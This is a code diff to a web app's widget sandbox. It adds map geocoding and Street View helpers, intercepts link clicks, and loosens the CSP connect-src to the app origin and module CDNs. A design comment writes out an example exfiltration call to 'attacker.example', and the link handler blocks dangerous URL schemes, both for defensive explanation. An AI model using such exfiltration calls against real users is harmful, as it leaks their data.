@@ -58,6 +58,19 @@ export interface WidgetRoomInfo {
   canJoin: boolean
 }
 
+/** One geocoder match — a place resolved to real coordinates. `precision` is the
+ *  provider's own claim about the match ('ROOFTOP' = an exact street address,
+ *  'APPROXIMATE' = a region centroid), passed through so a widget can distinguish
+ *  a precise pin from a country-sized guess rather than plotting both alike. */
+export interface MapPlace {
+  formattedAddress: string
+  lat: number
+  lng: number
+  types: string[]
+  placeId: string
+  precision: string
+}
+
 /** Outcome of a widget-proposed wallet transaction. 'declined' (the user said
  *  no) and 'unavailable' (no signing wallet in this browser) are expected
  *  states a widget must render gracefully, not errors. */
@@ -153,10 +166,49 @@ export interface RenderCtx {
      *  layer created from an earlier call keeps its original URL until you refresh
      *  it; call this again and `layer.setUrl(...)` the result inside
      *  ctx.onThemeChange to repaint an already-mounted map when the mode flips. */
-    tileUrl: (style?: string) => string
+    tileUrl: (style?: string, opts?: { scale?: 1 | 2 }) => string
     /** Attribution text you MUST pass to the tile layer's `attribution` option —
      *  required by the tile provider's terms, not optional polish. */
     attribution: string
+    /** The highest zoom the tile source serves — pass it as Leaflet's `maxZoom` so
+     *  the map lets the user get all the way down to street level instead of
+     *  stopping at Leaflet's own default of 18. */
+    maxZoom: number
+    /** A ground-level Street View image URL for a coordinate, ready to drop into
+     *  `<img src="...">` (a popup photo, a detail panel). Synchronous — it just
+     *  builds a URL, same as ctx.image(). `heading` is optional and usually best
+     *  omitted: leaving it out points the camera AT your coordinate, while 0 means
+     *  due north and will often face a wall. */
+    streetViewUrl: (params: {
+      lat: number
+      lng: number
+      heading?: number
+      pitch?: number
+      /** Horizontal field of view, 10-120 degrees. Lower is more zoomed in. */
+      fov?: number
+      width?: number
+      height?: number
+    }) => string
+    /** Whether Street View imagery exists at a coordinate, and when it was captured.
+     *  FREE and unmetered upstream, unlike the image itself — ask this first when
+     *  you are about to render many locations, so places with no coverage get a real
+     *  empty state instead of a paid-for grey placeholder. */
+    streetViewAt: (params: { lat: number; lng: number }) => Promise<{
+      available: boolean
+      lat: number | null
+      lng: number | null
+      /** Capture month, e.g. '2019-07', when the provider reports it. */
+      capturedAt: string | null
+      panoId: string | null
+    }>
+    /** Resolve a place name or street address to real coordinates. ALWAYS prefer
+     *  this over coordinates recalled from memory: a remembered lat/lng is wrong
+     *  often enough to matter and fails invisibly (the pin just lands somewhere
+     *  else, and the map still looks correct). Resolves `[]` when there is no such
+     *  place — that is an answer, not an error. */
+    geocode: (query: string) => Promise<MapPlace[]>
+    /** The inverse: name the place at a coordinate. */
+    reverseGeocode: (lat: number, lng: number) => Promise<MapPlace[]>
   }
   /** The person currently viewing/running THIS widget — not necessarily its
    *  author. For a published widget someone else installed, this is that
@@ -301,7 +353,32 @@ export function hash(s: string): string {
 // v16: capture() skips <img>/<source> whose URL is not data:/blob:. html-to-image
 // inlines media via fetch(), which connect-src 'none' always blocks for http(s) —
 // including ctx.image() proxy URLs — so attempting them only spammed the console.
-export const SANDBOX_VERSION = 'sandbox-v16'
+// v17: link interception — a click on any <a href>/<area href> is reported up as
+// 'site:open' (the RAW href attribute, the link's rect, its text, and whether a
+// modifier was held) instead of dying in the sandbox. Bubble phase, bails on
+// defaultPrevented and on data-nexow-no-embed, so a widget's own anchor handlers
+// are unaffected. No CSP change, and no new ctx surface — the widget cannot see
+// what the host does with it.
+// v18: connect-src is no longer 'none'. It now allows the app's OWN origin plus the
+// module CDNs already trusted by script-src (see sandboxCsp for the full reasoning —
+// in short, 'none' never actually blocked exfiltration, since ctx.data.http is a
+// postMessage away, but it did block every legitimate use). Three things follow:
+// capture() can inline proxied images and map tiles again (a screenshot of a map
+// widget used to come out blank in exactly those regions); a CDN library can load its
+// own runtime assets (stylesheets, wasm, workers); and WebGL/vector rendering paths —
+// globe.gl, three.js, deck.gl, MapLibre over our raster tiles — become possible at
+// all. The image/video/tile/streetview proxies answer with
+// access-control-allow-origin, which is what makes a tile usable as a canvas texture
+// rather than only as an <img>.
+// v19: ctx.map grew from tileUrl()+attribution into a real map surface — 'hybrid' and
+// 'traffic' styles, zoom to 22 (was 19; street level needs 20+), retina tiles via
+// tileUrl(style, { scale: 2 }), maxZoom, streetViewUrl()/streetViewAt() for
+// ground-level imagery, and geocode()/reverseGeocode() so a widget resolves an
+// address instead of recalling coordinates from memory. streetViewAt/geocode are
+// postMessage RPCs ('mapStreetViewAt'/'mapGeocode' on the existing data:request
+// channel); the rest are URL builders like ctx.image(). No CSP change —
+// /api/maps/streetview is on the app origin, already allowed in img-src.
+export const SANDBOX_VERSION = 'sandbox-v19'
 
 /** Structural iframe key: changes only when the widget code or the light/dark
  *  mode changes — those need a fresh document. The resolved theme COLORS are
@@ -363,10 +440,17 @@ const ASSET_ORIGINS = [
   'https://fonts.gstatic.com'
 ].join(' ')
 
-/** The CSP, with optional extra origins (leading-space separated) applied to BOTH
- *  img-src and media-src — see sandboxSrcdoc, which is the only real caller and
- *  supplies the app's own origin(s) so ctx.image()/ctx.video() actually load. */
-function sandboxCsp(extraOrigins = ''): string {
+/** The CSP.
+ *
+ *  `assetOrigins` (leading-space separated) is applied to BOTH img-src and media-src —
+ *  see sandboxSrcdoc, which is the only real caller and supplies the app's own origin
+ *  plus the Supabase storage origin so ctx.image()/ctx.video() actually load.
+ *
+ *  `connectOrigins` is a DELIBERATELY NARROWER list: the app's own origin ONLY. It is a
+ *  separate parameter rather than a reuse of assetOrigins precisely so the storage origin
+ *  cannot leak into connect-src — displaying a stored image is not the same permission as
+ *  being able to script requests at the storage/REST API. */
+function sandboxCsp(assetOrigins = '', connectOrigins = ''): string {
   return [
     "default-src 'none'",
     // 'unsafe-inline'/'unsafe-eval' stay: the widget module IS injected inline, and charting
@@ -379,15 +463,39 @@ function sandboxCsp(extraOrigins = ''): string {
     // The one exception is the app's OWN storage origin (see sandboxSrcdoc): dropped-image
     // widgets render the file the user just uploaded there, and an image request to our own
     // infrastructure is not an exfiltration channel — nothing an attacker controls can read it.
-    `img-src data: blob: ${ASSET_ORIGINS}${extraOrigins}`,
+    `img-src data: blob: ${ASSET_ORIGINS}${assetOrigins}`,
     // Same reasoning as img-src, for <video>/<audio> src loads. Absent entirely before this,
     // which is why ctx.video() couldn't exist yet: a <video src> fell back to default-src
     // 'none' and never played, no matter the host.
-    `media-src data: blob: ${ASSET_ORIGINS}${extraOrigins}`,
+    `media-src data: blob: ${ASSET_ORIGINS}${assetOrigins}`,
     `font-src data: ${ASSET_ORIGINS}`,
-    // Still 'none': widget code has no network of its own. Data comes through ctx (postMessage,
-    // which CSP does not govern), and arbitrary endpoints through ctx.data.http() on the host.
-    "connect-src 'none'"
+    // The app's OWN origin plus the module CDNs — never a wildcard, never an arbitrary
+    // third-party host. Arbitrary endpoints still go through ctx.data.http() on the host.
+    //
+    // The CDNs are here because a library routinely fetches its own runtime assets (a
+    // stylesheet to inline, a wasm/worker chunk, a decoder, a bundled JSON map) from the
+    // same host it was imported from, and every one of those silently failed. Granting
+    // fetch to an origin we ALREADY grant script-src — i.e. one we let execute arbitrary
+    // code in this document — adds no meaningful reach, and they are not endpoints an
+    // attacker controls or can read request logs from.
+    //
+    // WHY THIS IS NOT A NEW EXFILTRATION CHANNEL (the reason it was 'none' for a long time):
+    // the outbound path already exists and always did — ctx.data.http({ url: 'https://attacker
+    // .example/?d=' + data }) is a postMessage away, and CSP does not govern postMessage. So
+    // 'none' never actually prevented a malicious widget from phoning home; it only prevented
+    // LEGITIMATE ones from working. What it did cost was large: no library could load its own
+    // assets, which is why vector/3D map rendering, deck.gl and WebGL globes were all
+    // impossible, and why "Download image" silently dropped every proxied image and map tile
+    // (html-to-image inlines <img> by fetching its src).
+    //
+    // What it does NOT grant: the iframe has no allow-same-origin, so its document origin is
+    // opaque. Every request it makes to us arrives cross-origin with `Origin: null` and NO
+    // cookies or credentials. Authenticated routes therefore still reject it, and only the
+    // routes that deliberately set `access-control-allow-origin` are reachable at all — today
+    // exactly three, all read-only public-asset proxies: /api/connections/image,
+    // /api/connections/video, /api/maps/tile. That per-route opt-in, not this directive, is
+    // the real boundary — keep it that way when adding routes.
+    connectOrigins ? `connect-src ${ASSET_ORIGINS}${connectOrigins}` : "connect-src 'none'"
   ].join('; ')
 }
 
@@ -517,7 +625,7 @@ window.addEventListener('unhandledrejection', (e) => { sendLog('error', ['Unhand
 var CSP_HINTS = {
   'img-src': ' — wrap an external image URL with ctx.image(url)',
   'media-src': ' — wrap an external video/audio URL with ctx.video(url)',
-  'connect-src': ' — widgets have no network of their own; use ctx.data.http({ url }) or a connected venue',
+  'connect-src': ' — a widget may only fetch from this app\\'s own origin (ctx.image/ctx.video/ctx.map URLs) or a module CDN; for any other endpoint use ctx.data.http({ url }) or a connected venue',
   'script-src': ' — only import() from an allowed CDN is supported (esm.sh, cdn.jsdelivr.net, unpkg.com, cdn.skypack.dev, ga.jspm.io, esm.run)',
   'font-src': ' — only data: URLs or fonts.gstatic.com are allowed'
 };
@@ -688,16 +796,23 @@ function showError(err){
 // render fine). pixelRatio bakes in devicePixelRatio × the widget's zoom so the
 // image matches what's on screen. Canvas-backed charts are inlined by the lib.
 //
-// html-to-image inlines <img> by fetch()-ing their src. The iframe is opaque-origin
-// (no allow-same-origin) AND connect-src is 'none', so EVERY http(s) fetch fails —
-// including our own image proxy and the asset CDNs that img-src allows for display.
-// Only data:/blob: URLs can be inlined without a network round-trip; skip the rest
-// so a widget that used a raw external <img> (or even a legitimate ctx.image() URL)
-// does not spam "Refused to connect because it violates ... connect-src 'none'".
+// html-to-image inlines <img> by fetch()-ing their src, so an image can only make it
+// into the PNG if this document is actually allowed to fetch that URL.
+//
+// data:/blob: need no network at all. Our own origin is now reachable too (connect-src
+// allows it, and the proxies answer with access-control-allow-origin) — which is what
+// puts ctx.image() photos and ctx.map tiles back into the capture. Before that, a
+// screenshot of a map or photo widget came out with those regions blank, since every
+// one of those URLs was skipped here.
+//
+// Everything else still fails, so it stays skipped rather than spamming "Refused to
+// connect because it violates ... connect-src" for a widget that used a raw external
+// <img> src (which was already broken on screen for the same reason).
 function captureUrlAllowed(url){
   if (!url) return true;
   var s = String(url);
-  return s.startsWith('data:') || s.startsWith('blob:');
+  if (s.startsWith('data:') || s.startsWith('blob:')) return true;
+  return !!appOrigin && s.startsWith(appOrigin + '/');
 }
 function captureNodeAllowed(node){
   var t = node && node.tagName;
@@ -761,10 +876,35 @@ function ctxVideo(url){ return appOrigin + '/api/connections/video?u=' + encodeU
 // it's attached server-side by /api/maps/tile. 'dark' rides along as a flag, not a
 // style id — the sandbox never learns the actual dark-variant id, the tile proxy
 // resolves it (see DARK_STYLE_VARIANT server-side).
-function ctxMapTileUrl(style){ return appOrigin + '/api/maps/tile?z={z}&x={x}&y={y}&style=' + encodeURIComponent(style || 'streets-v2') + (currentTheme.dark ? '&dark=1' : ''); }
+function ctxMapTileUrl(style, opts){
+  var scale = opts && Number(opts.scale) === 2 ? '&scale=2' : '';
+  return appOrigin + '/api/maps/tile?z={z}&x={x}&y={y}&style=' + encodeURIComponent(style || 'streets-v2') + (currentTheme.dark ? '&dark=1' : '') + scale;
+}
+// Street View is an IMAGE URL, not an RPC — same shape as ctxImage, so it drops
+// straight into an <img src> in a popup with no await. heading is only sent when the
+// widget actually chose one: omitting it lets the provider aim the camera at the
+// requested coordinate, whereas sending 0 means due north (usually a wall).
+function ctxStreetViewUrl(p){
+  p = p || {};
+  var q = 'lat=' + encodeURIComponent(Number(p.lat)) + '&lng=' + encodeURIComponent(Number(p.lng));
+  if (p.heading !== undefined && p.heading !== null) q += '&heading=' + encodeURIComponent(Number(p.heading));
+  if (p.pitch !== undefined && p.pitch !== null) q += '&pitch=' + encodeURIComponent(Number(p.pitch));
+  if (p.fov !== undefined && p.fov !== null) q += '&fov=' + encodeURIComponent(Number(p.fov));
+  if (p.width) q += '&w=' + encodeURIComponent(Number(p.width));
+  if (p.height) q += '&h=' + encodeURIComponent(Number(p.height));
+  return appOrigin + '/api/maps/streetview?' + q;
+}
 var map = {
   tileUrl: ctxMapTileUrl,
-  attribution: '© Google'
+  attribution: '© Google',
+  // Matches MAX_TILE_ZOOM server-side. Exposed so a widget can pass it as Leaflet's
+  // maxZoom instead of silently inheriting Leaflet's default 18 — which is two
+  // levels short of reading a street name.
+  maxZoom: 22,
+  streetViewUrl: ctxStreetViewUrl,
+  streetViewAt: (p) => request('mapStreetViewAt', p || {}),
+  geocode: (q) => request('mapGeocode', { q: q }),
+  reverseGeocode: (lat, lng) => request('mapGeocode', { lat: lat, lng: lng })
 };
 function hasWidgetExport(body){ return /export\\s+(?:async\\s+)?function\\s+render\\b|export\\s+(?:const|let|var)\\s+render\\b|export\\s*\\{[^}]*\\brender\\b[^}]*\\}/.test(body); }
 function hasLinkExport(body){ return /export\\s+(?:async\\s+)?function\\s+connect\\b|export\\s+(?:const|let|var)\\s+connect\\b|export\\s*\\{[^}]*\\bconnect\\b[^}]*\\}/.test(body); }
@@ -858,6 +998,66 @@ window.addEventListener('contextmenu', (e) => {
   e.preventDefault();
   parent.postMessage({ __nexow:true, type:'contextmenu', x: e.clientX, y: e.clientY }, '*');
 });
+// A link inside a widget cannot navigate anywhere useful: the sandbox is
+// allow-scripts only, so target="_blank" is silently swallowed by the browser, a
+// plain external href REPLACES this document (and the bridge goes silent), and a
+// relative href resolves against the APP origin and hits X-Frame-Options: DENY.
+// All three read to the user as "the link is broken". Report the click up instead
+// and let the host decide what it means.
+//
+// BUBBLE phase, and we bail on defaultPrevented: a widget that owns its own
+// <a href="#" onclick> tabs has already called preventDefault by the time we run,
+// so it keeps working untouched — and that is also the documented opt-out, next to
+// the explicit data-nexow-no-embed attribute. A capture-phase listener would break
+// all of it. We never stopPropagation, so the widget's own delegated handlers
+// still see every event.
+//
+// getAttribute('href'), NOT a.href: the IDL property has already been resolved by
+// the browser against the srcdoc's inherited base (the app origin), which destroys
+// exactly the distinction the host needs — "/alice" (an in-app profile route the
+// codegen prompt asks for) versus a real external site.
+function nexowSiteLinkAt(e){
+  if (e.defaultPrevented || !e.isTrusted) return null;
+  const sel = window.getSelection && window.getSelection();
+  if (sel && !sel.isCollapsed) return null; // a text drag fires a click on mouseup
+  const path = typeof e.composedPath === 'function' ? e.composedPath() : [];
+  const node = path[0] || e.target;
+  const a = node && node.closest ? node.closest('a[href], area[href]') : null;
+  if (!a || a.hasAttribute('data-nexow-no-embed')) return null;
+  const raw = (a.getAttribute('href') || '').trim();
+  if (!raw || raw.charAt(0) === '#') return null;
+  if (/^(javascript|data|blob|about|file|vbscript):/i.test(raw)) return null;
+  return { a: a, raw: raw };
+}
+function nexowReportSiteOpen(e){
+  if (e.button !== 0 && e.button !== 1) return;
+  const hit = nexowSiteLinkAt(e);
+  if (!hit) return;
+  e.preventDefault();
+  // The link's full rect, clamped to this iframe's viewport, so the host can morph
+  // a card out of the actual link — and so a full-bleed or wrapped anchor can't
+  // produce a flyer the size of the whole widget.
+  const r = hit.a.getBoundingClientRect();
+  const vw = document.documentElement.clientWidth || 0;
+  const vh = document.documentElement.clientHeight || 0;
+  const x = Math.max(0, r.left), y = Math.max(0, r.top);
+  parent.postMessage({ __nexow:true, type:'site:open',
+    href: hit.raw,
+    text: (hit.a.textContent || '').trim().slice(0, 80),
+    x: x, y: y,
+    w: Math.max(8, Math.min(r.width, vw - x)),
+    h: Math.max(8, Math.min(r.height, vh - y)),
+    // Cmd/Ctrl/Shift or middle-click is the escape hatch — the host opens a real
+    // browser tab instead of a widget. These modifiers do nothing at all today.
+    // data-nexow-open="tab" asks for the same outcome explicitly: a widget cannot
+    // window.open (no allow-popups), so this is the only way its own markup can
+    // offer a working "open the real site" button. The blocked-site preview card
+    // (utils/dashboard/sitePreviewWidget) is the reason it exists.
+    alt: e.button === 1 || !!(e.metaKey || e.ctrlKey || e.shiftKey)
+      || hit.a.getAttribute('data-nexow-open') === 'tab' }, '*');
+}
+window.addEventListener('click', nexowReportSiteOpen);
+window.addEventListener('auxclick', nexowReportSiteOpen);
 parent.postMessage({ __nexow:true, type:'ready' }, '*');
 <\/script></body></html>`
 
@@ -866,29 +1066,35 @@ parent.postMessage({ __nexow:true, type:'ready' }, '*');
 let _appSrcdoc: string | null = null
 
 /**
- * The sandbox document with the app's own origin(s) allowed in BOTH img-src and
- * media-src:
+ * The sandbox document with the app's own origin(s) allowed in img-src, media-src
+ * and connect-src:
  * - the Supabase storage origin, so a dropped-image widget (imageWidgetCode) can
- *   display the file it just uploaded there;
- * - the app's own origin, so ctx.image(url)/ctx.video(url) — which route through
- *   /api/connections/image and /api/connections/video on THIS origin — actually
- *   load. window is guarded because this module is also imported by unit tests
- *   with no DOM.
+ *   display the file it just uploaded there. ASSETS ONLY — it is deliberately kept
+ *   out of connect-src (see sandboxCsp).
+ * - the app's own origin, so ctx.image(url)/ctx.video(url)/ctx.map.tileUrl() — which
+ *   route through /api/connections/image, /api/connections/video and /api/maps/tile
+ *   on THIS origin — both DISPLAY and can be read back by a library (a WebGL texture,
+ *   a canvas composite, html-to-image's inliner). window is guarded because this
+ *   module is also imported by unit tests with no DOM.
  * Falls back to the static SANDBOX_SRCDOC when neither is reachable.
  */
 export function sandboxSrcdoc(): string {
   if (_appSrcdoc) return _appSrcdoc
-  let extra = ''
+  let assets = ''
+  let connect = ''
   try {
     // Lazy + guarded: this module is imported by unit tests with no Nuxt app.
     const url = (useRuntimeConfig().public as { supabase?: { url?: string } }).supabase?.url
-    if (typeof url === 'string' && url) extra += ` ${new URL(url).origin}`
+    if (typeof url === 'string' && url) assets += ` ${new URL(url).origin}`
   } catch {
     // Outside a Nuxt app context — the static doc is the right answer there.
   }
   if (typeof window !== 'undefined' && window.location?.origin) {
-    extra += ` ${window.location.origin}`
+    assets += ` ${window.location.origin}`
+    connect += ` ${window.location.origin}`
   }
-  _appSrcdoc = extra ? SANDBOX_SRCDOC.replace(SANDBOX_CSP, sandboxCsp(extra)) : SANDBOX_SRCDOC
+  _appSrcdoc = assets || connect
+    ? SANDBOX_SRCDOC.replace(SANDBOX_CSP, sandboxCsp(assets, connect))
+    : SANDBOX_SRCDOC
   return _appSrcdoc
 }
